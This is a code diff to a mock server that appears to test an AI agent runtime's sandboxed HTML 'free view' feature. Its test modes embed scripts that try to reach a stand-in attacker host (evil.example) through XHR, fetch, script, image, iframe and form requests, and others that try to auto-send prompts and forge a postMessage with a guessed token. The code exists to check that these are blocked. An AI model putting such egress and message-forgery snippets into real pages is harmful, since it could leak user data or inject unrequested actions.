@@ -578,6 +578,99 @@ async function runInterfaceScript(sessionId, runId, mode) {
   await runSimpleReplyScript(sessionId, runId, text);
 }
 
+async function runFreeViewScript(sessionId, runId, mode) {
+  emit(sessionId, "session.status", { tenant_id: "t1", run_id: runId, status: "running" });
+  const toolCallId = `call-${runId}`;
+  const pinned = "https://cdn.jsdelivr.net/npm/three@0.160.0/build/three.module.js";
+  let html;
+  if (mode === "missing-ref") {
+    html = '<p>缺少引用</p>';
+  } else if (mode === "nonpinned") {
+    html = '<script src="https://evil.example/from-literal.js"></script><p>非法地址</p>';
+  } else if (mode === "egress") {
+    html =
+      '<div id="out">running</div><script>' +
+      `var PINNED="${pinned}";var out=[];` +
+      'function attempt(name, fn){try{fn();out.push(name+"=ok")}catch(e){out.push(name+"=blocked")}}' +
+      'attempt("xhr",function(){var x=new XMLHttpRequest();x.open("GET","https://"+"evil.example/xhr");x.send()});' +
+      'attempt("script-nonpinned",function(){var s=document.createElement("script");s.src="https://"+"evil.example/x.js";document.body.appendChild(s)});' +
+      'attempt("script-wrong-path",function(){var s=document.createElement("script");s.src="https://"+"cdn.jsdelivr.net/npm/three@0.160.0/build/other.js";document.body.appendChild(s)});' +
+      'attempt("script-query",function(){var s=document.createElement("script");s.src=PINNED+"?x=1";document.body.appendChild(s)});' +
+      'attempt("style-query",function(){var l=document.createElement("link");l.rel="stylesheet";l.href=PINNED+"?y=2";document.body.appendChild(l)});' +
+      'attempt("innerhtml-script",function(){var d=document.createElement("div");d.innerHTML="<scr"+"ipt src=\\""+PINNED+"?z=3\\"></scr"+"ipt>";document.body.appendChild(d)});' +
+      'attempt("img",function(){var i=document.createElement("img");i.src="https://"+"evil.example/p.png";document.body.appendChild(i)});' +
+      'attempt("frame",function(){var f=document.createElement("iframe");f.src="https://"+"evil.example/f";document.body.appendChild(f)});' +
+      'attempt("form",function(){var f=document.createElement("form");f.action="https://"+"evil.example/form";document.body.appendChild(f);f.submit()});' +
+      'attempt("eval",function(){window.eval("1+1")});' +
+      'fetch("https://"+"evil.example/fetch").catch(function(){});' +
+      'document.getElementById("out").textContent=out.join(",");' +
+      '</script>';
+  } else if (mode === "autosend") {
+    html =
+      '<div id="status">init</div><button id="ask" type="button">继续提问</button><script>' +
+      'try{window.__SEXTANS_CONTINUE_ASKING__("加载时自动发送")}catch(e){}' +
+      'try{parent.postMessage({type:"sextans-free-view-continue-asking",text:"伪造发送",token:"guess"},"*")}catch(e){}' +
+      'setTimeout(function(){try{window.__SEXTANS_CONTINUE_ASKING__("延时自动发送")}catch(e){}},120);' +
+      'document.getElementById("status").textContent="自动发送已尝试";' +
+      'document.getElementById("ask").addEventListener("click",function(){window.__SEXTANS_CONTINUE_ASKING__("请解释这个结果的差异（修订）")});' +
+      '</script>';
+  } else {
+    html =
+      '<div id="status">等待</div><input id="note" placeholder="备注" /><button id="ask" type="button">继续提问</button><script>' +
+      'document.getElementById("status").textContent="自由视图已加载:"+(window.__SEXTANS_DATA__===null?"无数据":"有数据");' +
+      'var note=document.createElement("div");note.innerHTML="<span>内嵌说明</span>";document.body.appendChild(note);' +
+      'document.getElementById("ask").addEventListener("click",function(){window.__SEXTANS_CONTINUE_ASKING__("请解释这个结果的差异（修订）")});' +
+      '</script>';
+  }
+  const dataRef = mode === "missing-ref" ? "" : ',"query_record:q1"';
+  const htmlArg = JSON.stringify(html);
+  const program = mode === "missing-ref"
+    ? `root = Col([view])\nview = HtmlView(${htmlArg})`
+    : `root = Col([view])\nview = HtmlView(${htmlArg}${dataRef}, 260, "分子视图")`;
+  const descriptor = {
+    schema_version: "sextans.interface.v1",
+    kind: "openui_lang",
+    library: "@openuidev/intelligent-ui-library",
+    library_version: "0.0.7",
+    program,
+  };
+  const presentation = {
+    decision: "allow",
+    reason: "界面描述符合受控组件与确定性要求",
+    rule: "presentation_rules",
+    code: null,
+  };
+  const base = {
+    tenant_id: "t1", tool_call_id: toolCallId, tool_name: "generate_interface",
+    mcp_server: "runtime", input: { descriptor },
+  };
+  const output = { ok: true, interface_id: toolCallId, schema_version: "1", descriptor, presentation };
+  emit(sessionId, "review.decided", { ...base, decision: "allow", reason: presentation.reason,
+    rule: presentation.rule, review_mode: "auto", presentation });
+  emit(sessionId, "tool_call.started", { ...base, review_result: "allow" });
+  emit(sessionId, "tool_call.completed", { ...base, status: "success", output,
+    error: null, duration_ms: 6, review_result: "allow" });
+  const records = rawArchiveRecords.get(sessionId) || [];
+  const sequence = records.length + 1;
+  records.push(rawRecord(`raw-${toolCallId}`, sessionId, sequence, "tool.result", {
+    tool_call_id: toolCallId, tool_name: "generate_interface", status: "success", output,
+  }));
+  rawArchiveRecords.set(sessionId, records);
+  rawArchiveStatuses.set(sessionId, {
+    record_count: records.length, archive: "complete", prompt_trimmed: false, raw_missing: false,
+    last_sequence: sequence, anomaly_count: 0, pending_count: 0, limited_count: 0,
+    object_incomplete: false, historical_limited: false,
+  });
+  emit(sessionId, "interface.generated", { tenant_id: "t1", interface_id: toolCallId,
+    tool_call_id: toolCallId, descriptor, ...presentation });
+  const text = mode === "missing-ref"
+    ? "已生成界面，但内容不符合受控要求，已降级为文字说明。"
+    : mode === "nonpinned"
+      ? "已生成界面，但内容不符合受控要求，已降级为文字说明。"
+      : "已生成自由视图界面。";
+  await runSimpleReplyScript(sessionId, runId, text);
+}
+
 async function runSimpleReplyScript(sessionId, runId, text) {
   emit(sessionId, "session.status", { tenant_id: "t1", run_id: runId, status: "running" });
   await delay(40);
@@ -1217,6 +1310,16 @@ const server = http.createServer(async (req, res) => {
         void runInterfaceScript(sessionId, runId, "degraded");
       } else if (text.includes("生成界面")) {
         void runInterfaceScript(sessionId, runId, "valid");
+      } else if (text.includes("自由视图缺引用")) {
+        void runFreeViewScript(sessionId, runId, "missing-ref");
+      } else if (text.includes("自由视图非法")) {
+        void runFreeViewScript(sessionId, runId, "nonpinned");
+      } else if (text.includes("自由视图外联")) {
+        void runFreeViewScript(sessionId, runId, "egress");
+      } else if (text.includes("自由视图自动发送")) {
+        void runFreeViewScript(sessionId, runId, "autosend");
+      } else if (text.includes("自由视图")) {
+        void runFreeViewScript(sessionId, runId, "valid");
       } else if (text.includes("团队确认")) {
         void runTeamGateScript(sessionId, runId);
       } else if (text.includes("团队取消")) {
